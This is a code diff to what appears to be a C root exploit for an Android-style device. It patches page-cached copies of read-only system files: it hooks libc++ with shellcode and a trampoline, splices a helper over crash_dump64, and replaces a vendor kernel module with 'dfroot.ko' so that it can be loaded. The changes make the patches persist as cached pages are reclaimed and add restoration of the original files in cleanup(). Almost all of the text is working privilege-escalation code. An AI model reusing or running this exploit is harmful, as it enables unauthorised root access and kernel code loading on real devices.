@@ -37,9 +37,22 @@ static uint32_t g_seq = 1;
 static size_t   g_ko_len;    /* embedded module size, set by patch_ko() */
 static char    *g_ko_patched; /* padded ko bytes, kept for re-patching */
 static size_t   g_ko_padded;
+static char    *g_ko_orig;    /* original vendor bytes, restored by cleanup() */
+static char    *g_cd_orig;    /* original crash_dump bytes, restored by cleanup() */
+static size_t   g_cd_padded;
+static char    *g_helper_data;   /* padded splicehelper blob, for re-lands */
+static size_t   g_helper_padded;
 /* Page-cache patches decay (clean, reclaimable pages), so the poll loop
  * re-lands them continuously; silence the per-block success spam then. */
 static int      g_quiet;
+/* While a ko re-land storms through ~844 helper spawns (~2 s), re-land the
+ * hook pages every few blocks - the storm's memory pressure decays them
+ * within ~500 ms and the next hook caller would execute garbage. */
+static void   (*g_poke_fn)(void);
+/* When set, patch_file_cbc snapshots the pre-patch bytes of this path
+ * (block by block) into g_orig_save - used to restore the ko in cleanup(). */
+static char    *g_orig_save;
+static const char *g_orig_path;
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
@@ -237,6 +250,10 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
             }
         }
 
+        if (g_orig_save && path == g_orig_path)
+            memcpy(g_orig_save + i * 16, old_content, 16);
+        if (g_poke_fn && (i & 63) == 63) g_poke_fn();
+
         uint8_t desired[16] = {0};
         memcpy(desired, payload + i * 16, 16);
 
@@ -383,24 +400,42 @@ static int patch_helper(void) {
     const char *cd_base = strrchr(kCrashDump, '/');
     cd_base = cd_base ? cd_base + 1 : kCrashDump;
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", cd_base); return -1; }
+    /* Keep the padded helper bytes for decay checks + re-lands, and the
+     * original file content for cleanup(). */
+    if (!g_helper_data || g_helper_padded != len) {
+        free(g_helper_data);
+        g_helper_data = buf;
+        g_helper_padded = len;
+    } else {
+        memcpy(g_helper_data, buf, len);
+        free(buf);
+    }
+    if (!g_cd_orig) {
+        g_cd_orig = malloc(len);
+        if (g_cd_orig) {
+            int fd = open(kCrashDump, O_RDONLY);
+            g_cd_padded = (fd >= 0 &&
+                           pread(fd, g_cd_orig, len, 0) == (ssize_t)len) ? len : 0;
+            if (fd >= 0) close(fd);
+            if (!g_cd_padded) { free(g_cd_orig); g_cd_orig = NULL; }
+        }
+    }
     if (!g_quiet)
         printf("patch: %s <- splicehelper (%zu bytes)\n", cd_base, len);
-    int ret = patch_file_cbc(kCrashDump, buf, len, 0, 0);
-    if (ret) { free(buf); printf("patch: %s patch failed: %d\n", cd_base, ret); return ret; }
+    int ret = patch_file_cbc(kCrashDump, g_helper_data, len, 0, 0);
+    if (ret) { printf("patch: %s patch failed: %d\n", cd_base, ret); return ret; }
 
     uint8_t verify[16];
     int vfd = open(kCrashDump, O_RDONLY);
     if (vfd >= 0) {
         ssize_t n = pread(vfd, verify, 16, 16);
         close(vfd);
-        if (n == 16 && memcmp(verify, buf + 16, 16) != 0) {
+        if (n == 16 && memcmp(verify, g_helper_data + 16, 16) != 0) {
             printf("patch: crash_dump64 verification failed\n");
             printf("patch: DEVICE NOT VULNERABLE\n");
-            free(buf);
             return -1;
         }
     }
-    free(buf);
     return 0;
 }
 
@@ -429,8 +464,18 @@ static int patch_ko(void) {
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
     if (!buf) { printf("patch: ko pad16 alloc failed\n"); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
+    /* Snapshot the original vendor bytes block-by-block during the patch
+     * (the only read access we get is the helper's, one block per spawn).
+     * cleanup() puts them back. */
+    free(g_ko_orig);
+    g_ko_orig = malloc(len);
+    g_orig_save = g_ko_orig;
+    g_orig_path = libcxx_ko_target;
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
+    g_orig_save = NULL;
+    g_orig_path = NULL;
     if (ret) {
+        free(g_ko_orig); g_ko_orig = NULL;   /* partial snapshot: unusable */
         free(buf);
         printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
         return ret;
@@ -443,15 +488,65 @@ static int patch_ko(void) {
     return 0;
 }
 
-static void cleanup(void) {
+/* Compare n bytes of path at off against want: 0 same, 1 differs, -1 open
+ * error (treated as differs so the caller attempts a re-land). */
+static int page_differs(const char *path, off64_t off, const char *want, size_t n) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return 1;
+    char cur[2048];
+    if (n > sizeof(cur)) n = sizeof(cur);
+    ssize_t got = pread(fd, cur, n, off);
+    close(fd);
+    if (got != (ssize_t)n) return 1;
+    return memcmp(cur, want, n) != 0;
+}
+
+/* Re-land the hook pages if and only if they decayed. A pread check is
+ * free; a re-land is one ESP write per 16-byte block. Called every poll
+ * tick and (via g_poke_fn) between ko blocks during a re-land storm. */
+static void re_land_hook_pages(void) {
     if (!g_libcxx_r.valid) return;
-    printf("\n=== cleanup ===\n");
-    printf("restoring trampoline in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
-                   (size_t)g_libcxx_r.tramp_aligned, 0);
-    printf("restoring shellcode in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_padded,
-                   (size_t)g_libcxx_r.shell_off, 0);
+    void (*saved)(void) = g_poke_fn;
+    g_poke_fn = NULL;                       /* never recurse */
+    int was_quiet = g_quiet;
+    g_quiet = 1;
+    if (page_differs(g_libcxx_r.lib, (off64_t)g_libcxx_r.shell_off,
+                     g_libcxx_r.shell_patched, g_libcxx_r.shell_padded))
+        patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_patched,
+                       g_libcxx_r.shell_padded, (off64_t)g_libcxx_r.shell_off, 0);
+    if (page_differs(g_libcxx_r.lib, (off64_t)g_libcxx_r.tramp_aligned,
+                     (char *)g_libcxx_r.tramp_blk, 16))
+        patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_blk, 16,
+                       (off64_t)g_libcxx_r.tramp_aligned, 0);
+    g_quiet = was_quiet;
+    g_poke_fn = saved;
+}
+
+static void cleanup(void) {
+    if (g_libcxx_r.valid) {
+        printf("\n=== cleanup ===\n");
+        printf("restoring trampoline in %s\n", g_libcxx_r.lib);
+        patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
+                       (size_t)g_libcxx_r.tramp_aligned, 0);
+        printf("restoring shellcode in %s\n", g_libcxx_r.lib);
+        patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_padded,
+                       (size_t)g_libcxx_r.shell_off, 0);
+    }
+    /* The spliced helper breaks tombstones and the glued ko breaks nothing,
+     * but leave the device as we found it. Ko first (its restore still
+     * needs the spliced helper), crash_dump32 last. */
+    if (g_ko_orig) {
+        g_quiet = 1;
+        patch_file_cbc(libcxx_ko_target, g_ko_orig, g_ko_padded, 0, 1);
+        g_quiet = 0;
+        printf("restored %s\n", libcxx_ko_target);
+    }
+    if (g_cd_orig) {
+        g_quiet = 1;
+        patch_file_cbc(kCrashDump, g_cd_orig, g_cd_padded, 0, 0);
+        g_quiet = 0;
+        printf("restored %s\n", kCrashDump);
+    }
 }
 
 int find_hook_target(const char *lib, const char *sym,
@@ -844,24 +939,39 @@ static int exploit(void) {
 
     for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
         usleep(10000);
-        /* Page-cache patches land as CLEAN pages: reclaim drops them and
-         * the EROFS original reappears (this is what killed init on grass
-         * - a half-decayed mix executed as code). Re-land the hook pages
-         * every iteration and the ko every 500 ms; the blob re-attempts
-         * insmod on every hook call until the module actually loads. */
-        if (g_libcxx_r.valid) {
+        /* Page-cache patches land as CLEAN pages and decay under memory
+         * pressure (confirmed on grass: within ~500 ms of a spawn storm).
+         * Re-land ONLY what a pread check proves decayed - a check is a
+         * couple of preads, a re-land is one ESP write per 16-byte block.
+         * NEVER run the ko re-land storm unconditionally: its ~844 helper
+         * spawns stall this loop ~2 s, the hook pages decay meanwhile and
+         * the next hook caller executes garbage (watch reboots). */
+        re_land_hook_pages();
+        if (g_helper_data && page_differs(kCrashDump, 0, g_helper_data,
+                                          g_helper_padded)) {
             g_quiet = 1;
-            patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_patched,
-                           g_libcxx_r.shell_padded,
-                           (off64_t)g_libcxx_r.shell_off, 0);
-            patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_blk, 16,
-                           (off64_t)g_libcxx_r.tramp_aligned, 0);
-            if (elapsed % 500 == 0 && g_ko_patched) {
-                patch_helper();
+            patch_file_cbc(kCrashDump, g_helper_data, g_helper_padded, 0, 0);
+            g_quiet = 0;
+        }
+        if (elapsed >= 500 && elapsed % 100 == 0 && g_ko_patched) {
+            /* ko decay check: 4 page samples via the helper bridge
+             * (~2.5 ms per spawn). Re-land only when one differs. */
+            int decayed = 0;
+            for (size_t s = 0; s * 4096 < g_ko_padded && !decayed; s++) {
+                uint8_t sample[16];
+                off64_t soff = (off64_t)(s * 4096);
+                if (read_vendor_content(soff, sample) == 0 &&
+                    memcmp(sample, g_ko_patched + s * 4096, 16) != 0)
+                    decayed = 1;
+            }
+            if (decayed) {
+                g_quiet = 1;
+                g_poke_fn = re_land_hook_pages;
                 patch_file_cbc(libcxx_ko_target, g_ko_patched, g_ko_padded,
                                0, 1);
+                g_poke_fn = NULL;
+                g_quiet = 0;
             }
-            g_quiet = 0;
         }
         for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
